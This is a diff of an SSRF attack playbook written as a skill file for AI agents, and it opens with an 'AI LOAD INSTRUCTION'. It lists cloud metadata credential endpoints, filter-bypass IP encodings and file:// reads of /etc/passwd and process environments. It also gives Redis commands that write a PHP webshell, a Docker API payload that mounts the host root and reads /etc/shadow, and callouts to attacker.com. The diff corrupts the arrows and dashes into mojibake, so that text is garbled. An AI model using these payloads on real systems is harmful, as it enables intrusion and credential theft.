@@ -1,25 +1,26 @@
----
+﻿---
 name: ssrf-server-side-request-forgery
+cwe: [CWE-918]
 description: >-
   SSRF playbook. Use when the server fetches URLs, resolves hostnames, imports remote content, or can be driven toward internal networks, cloud metadata, or secondary protocols.
 ---
 
-# SKILL: Server-Side Request Forgery (SSRF) — Expert Attack Playbook
+# SKILL: Server-Side Request Forgery (SSRF) â€” Expert Attack Playbook
 
-> **AI LOAD INSTRUCTION**: Expert SSRF techniques. Covers URL filter bypass, cloud metadata endpoints, protocol exploitation, blind SSRF detection, and chaining to RCE. Base models know basic 169.254.169.254 — this file covers what they miss. For real-world CVE chains, DNS Rebinding deep dives, K8s SSRF, and SSRF → Redis → RCE full exploitation, load the companion [SCENARIOS.md](./SCENARIOS.md).
+> **AI LOAD INSTRUCTION**: Expert SSRF techniques. Covers URL filter bypass, cloud metadata endpoints, protocol exploitation, blind SSRF detection, and chaining to RCE. Base models know basic 169.254.169.254 â€” this file covers what they miss. For real-world CVE chains, DNS Rebinding deep dives, K8s SSRF, and SSRF â†’ Redis â†’ RCE full exploitation, load the companion [SCENARIOS.md](./SCENARIOS.md).
 
 ## 0. QUICK START
 
 ### Extended Scenarios
 
 Also load [SCENARIOS.md](./SCENARIOS.md) when you need:
-- WebLogic SSRF (CVE-2014-4210) — `uddiexplorer/SearchPublicRegistries.jsp` + `operator` parameter + `%0D%0A` CRLF to inject Redis commands
-- SSRF → internal Redis → write crontab reverse shell complete payload chain
-- DNS Rebinding deep dive — TTL=0 trick, initial-legit→second-internal resolution, `rbndr.us` service
+- WebLogic SSRF (CVE-2014-4210) â€” `uddiexplorer/SearchPublicRegistries.jsp` + `operator` parameter + `%0D%0A` CRLF to inject Redis commands
+- SSRF â†’ internal Redis â†’ write crontab reverse shell complete payload chain
+- DNS Rebinding deep dive â€” TTL=0 trick, initial-legitâ†’second-internal resolution, `rbndr.us` service
 - Kubernetes SSRF (CVE-2020-8555) and bypass (CVE-2020-8562) via DNS rebinding
-- SSRF through PDF/screenshot generators — `<iframe>` and `<img>` in HTML-to-PDF
-- Gopher protocol full TCP injection — Redis, MySQL, FastCGI payloads via Gopherus
-- URL parser confusion for filter bypass — `#@`, `\@`, `%00@`, IPv6-mapped IPv4
+- SSRF through PDF/screenshot generators â€” `<iframe>` and `<img>` in HTML-to-PDF
+- Gopher protocol full TCP injection â€” Redis, MySQL, FastCGI payloads via Gopherus
+- URL parser confusion for filter bypass â€” `#@`, `\@`, `%00@`, IPv6-mapped IPv4
 
 ### Advanced Reference
 
@@ -91,12 +92,12 @@ link=          src=        data=         ref=
 
 ```
 Step 1: Supply your Burp Collaborator / interact.sh URL
-        → Check server initiates outbound connection (full SSRF confirmed)
+        â†’ Check server initiates outbound connection (full SSRF confirmed)
 
-Step 2: If no callback → test time-based (open port = fast, closed = slow/reset):
+Step 2: If no callback â†’ test time-based (open port = fast, closed = slow/reset):
         Compare response time for:
-        http://192.168.1.1:22   (likely open → fast)
-        http://192.168.1.1:9999 (likely closed → slow/timeout)
+        http://192.168.1.1:22   (likely open â†’ fast)
+        http://192.168.1.1:9999 (likely closed â†’ slow/timeout)
 
 Step 3: Try accessing localhost services:
         http://127.0.0.1:8080
@@ -104,15 +105,15 @@ Step 3: Try accessing localhost services:
         http://127.0.0.1:6379  (Redis)
         http://127.0.0.1:9200  (Elasticsearch)
         http://127.0.0.1:5984  (CouchDB)
-        http://127.0.0.1:2375  (Docker daemon — critical!)
+        http://127.0.0.1:2375  (Docker daemon â€” critical!)
         http://127.0.0.1:4840  (internal admin)
 ```
 
 ---
 
-## 3. CLOUD METADATA ENDPOINTS — MUST-TRY
+## 3. CLOUD METADATA ENDPOINTS â€” MUST-TRY
 
-### AWS EC2 IMDSv1 (no auth required — critical)
+### AWS EC2 IMDSv1 (no auth required â€” critical)
 ```
 http://169.254.169.254/latest/meta-data/
 http://169.254.169.254/latest/meta-data/iam/security-credentials/
@@ -122,14 +123,14 @@ http://169.254.169.254/latest/meta-data/hostname
 http://169.254.169.254/latest/meta-data/public-keys/0/openssh-key
 ```
 
-### AWS IMDSv2 (token required — but check if SSRF can GET the token)
+### AWS IMDSv2 (token required â€” but check if SSRF can GET the token)
 ```
 Step 1: PUT http://169.254.169.254/latest/api/token
         Header: X-aws-ec2-metadata-token-ttl-seconds: 21600
 Step 2: GET http://169.254.169.254/latest/meta-data/
         Header: X-aws-ec2-metadata-token: TOKEN
 ```
-**If SSRF supports custom headers → full IMDSv2 bypass**.
+**If SSRF supports custom headers â†’ full IMDSv2 bypass**.
 
 ### Google Cloud
 ```
@@ -169,23 +170,23 @@ When `169.254.169.254`, `127.0.0.1`, `localhost` are blocked:
 127.0.0.1
 127.1
 127.0.1
-127.000.000.001    ← octal padding
-0x7f000001         ← hex
-2130706433         ← decimal (0x7f000001)
-0177.0000.0000.0001  ← octal
-[::]               ← IPv6 loopback
-[::1]              ← IPv6 loopback
-[::ffff:127.0.0.1] ← IPv4-mapped IPv6
+127.000.000.001    â† octal padding
+0x7f000001         â† hex
+2130706433         â† decimal (0x7f000001)
+0177.0000.0000.0001  â† octal
+[::]               â† IPv6 loopback
+[::1]              â† IPv6 loopback
+[::ffff:127.0.0.1] â† IPv4-mapped IPv6
 ```
 
 ### 169.254.169.254 Variants
 ```
 169.254.169.254
-2852039166               ← decimal
-0xa9fea9fe               ← hex
-0251.0376.0251.0376      ← octal
-[::ffff:169.254.169.254] ← IPv6
-169.254.169.254.nip.io   ← DNS rebinding service
+2852039166               â† decimal
+0xa9fea9fe               â† hex
+0251.0376.0251.0376      â† octal
+[::ffff:169.254.169.254] â† IPv6
+169.254.169.254.nip.io   â† DNS rebinding service
 ```
 
 ### Private Network Ranges
@@ -193,15 +194,15 @@ When `169.254.169.254`, `127.0.0.1`, `localhost` are blocked:
 10.0.0.0/8
 172.16.0.0/12
 192.168.0.0/16
-fc00::/7  ← IPv6 private
+fc00::/7  â† IPv6 private
 ```
 
 ### Bypass Filter via DNS Input
 If filter checks DNS-resolved IP (not hostname):
 ```
-http://attacker.com/  ← DNS A record points to 169.254.169.254
+http://attacker.com/  â† DNS A record points to 169.254.169.254
 ```
-Use DNS rebinding: initial lookup returns valid IP → passes filter → second request returns internal IP.
+Use DNS rebinding: initial lookup returns valid IP â†’ passes filter â†’ second request returns internal IP.
 
 ---
 
@@ -212,17 +213,17 @@ When `http://` is allowed or weakly filtered:
 ```
 file:///etc/passwd
 file:///proc/self/environ
-file:///proc/net/arp   ← reveals internal network ARP table
-file:///proc/net/tcp   ← open network connections
+file:///proc/net/arp   â† reveals internal network ARP table
+file:///proc/net/tcp   â† open network connections
 
-dict://127.0.0.1:6379/INFO   ← Redis INFO command via dict://
+dict://127.0.0.1:6379/INFO   â† Redis INFO command via dict://
 
-gopher://127.0.0.1:6379/_INFO%0d%0a   ← Redis via gopher
-gopher://127.0.0.1:9200/   ← Elasticsearch
+gopher://127.0.0.1:6379/_INFO%0d%0a   â† Redis via gopher
+gopher://127.0.0.1:9200/   â† Elasticsearch
 
-sftp://attacker.com:11111/   ← triggers SFTP connection (credential hash)
-ldap://attacker.com:389/     ← triggers LDAP bind
-ftp://attacker.com/          ← triggers FTP connection
+sftp://attacker.com:11111/   â† triggers SFTP connection (credential hash)
+ldap://attacker.com:389/     â† triggers LDAP bind
+ftp://attacker.com/          â† triggers FTP connection
 ```
 
 ### Redis Gopher SSRF (full RCE potential)
@@ -247,9 +248,9 @@ When response doesn't reflect fetched content:
 
 ### Docker API (2375 unauthenticated)
 ```
-http://127.0.0.1:2375/v1.24/containers/json      ← list containers
-http://127.0.0.1:2375/v1.24/images/json          ← list images
-# Create privileged container → escape to host:
+http://127.0.0.1:2375/v1.24/containers/json      â† list containers
+http://127.0.0.1:2375/v1.24/images/json          â† list images
+# Create privileged container â†’ escape to host:
 POST http://127.0.0.1:2375/v1.24/containers/create
 {"Image":"alpine","Cmd":["cat","/etc/shadow"],"HostConfig":{"Binds":["/:/host"]}}
 ```
@@ -261,7 +262,7 @@ http://127.0.0.1:9200/.kibana/_search
 http://127.0.0.1:9200/INDEX_NAME/_search?q=*
 ```
 
-### Redis (6379 — no-auth common)
+### Redis (6379 â€” no-auth common)
 ```
 dict://127.0.0.1:6379/CONFIG:SET:dir:/var/www/html
 dict://127.0.0.1:6379/CONFIG:SET:dbfilename:shell.php
@@ -273,7 +274,7 @@ dict://127.0.0.1:6379/BGSAVE
 ```
 http://127.0.0.1:8080/admin
 http://127.0.0.1:8443/admin
-http://127.0.0.1:9000/actuator   ← Spring Boot actuator (exposed endpoints)
+http://127.0.0.1:9000/actuator   â† Spring Boot actuator (exposed endpoints)
 http://127.0.0.1:9000/actuator/env
 http://127.0.0.1:9000/actuator/heapdump
 ```
@@ -284,25 +285,25 @@ http://127.0.0.1:9000/actuator/heapdump
 
 ```
 SSRF parameter found?
-├── Try http://169.254.169.254/ directly → blocked?
-│   ├── Try decimal/hex/octal variants
-│   ├── Try IPv6 variants [::ffff:169.254.169.254]
-│   ├── Try DNS rebinding (nip.io, custom NS)
-│   └── Try redirect: attacker.com → 169.254.169.254 (302)
-│
-├── Try http://127.0.0.1/ → blocked?
-│   ├── Try 127.1 / 127.0.1 / 0x7f000001 / 2130706433
-│   ├── Try localhost → might not be blocked
-│   └── Try IPv6 [::1]
-│
-├── What protocols are allowed?
-│   ├── dict:// → test Redis, Memcached
-│   ├── gopher:// → full TCP data injection (target Redis/SMTP)
-│   ├── file:// → local file read
-│   └── sftp:// ldap:// ftp:// → network interactions
-│
-└── Blind SSRF → use Burp Collaborator
-    └── DNS-only → use DNS rebinding or SSRF with OOB DNS
+â”œâ”€â”€ Try http://169.254.169.254/ directly â†’ blocked?
+â”‚   â”œâ”€â”€ Try decimal/hex/octal variants
+â”‚   â”œâ”€â”€ Try IPv6 variants [::ffff:169.254.169.254]
+â”‚   â”œâ”€â”€ Try DNS rebinding (nip.io, custom NS)
+â”‚   â””â”€â”€ Try redirect: attacker.com â†’ 169.254.169.254 (302)
+â”‚
+â”œâ”€â”€ Try http://127.0.0.1/ â†’ blocked?
+â”‚   â”œâ”€â”€ Try 127.1 / 127.0.1 / 0x7f000001 / 2130706433
+â”‚   â”œâ”€â”€ Try localhost â†’ might not be blocked
+â”‚   â””â”€â”€ Try IPv6 [::1]
+â”‚
+â”œâ”€â”€ What protocols are allowed?
+â”‚   â”œâ”€â”€ dict:// â†’ test Redis, Memcached
+â”‚   â”œâ”€â”€ gopher:// â†’ full TCP data injection (target Redis/SMTP)
+â”‚   â”œâ”€â”€ file:// â†’ local file read
+â”‚   â””â”€â”€ sftp:// ldap:// ftp:// â†’ network interactions
+â”‚
+â””â”€â”€ Blind SSRF â†’ use Burp Collaborator
+    â””â”€â”€ DNS-only â†’ use DNS rebinding or SSRF with OOB DNS
 ```
 
 ---
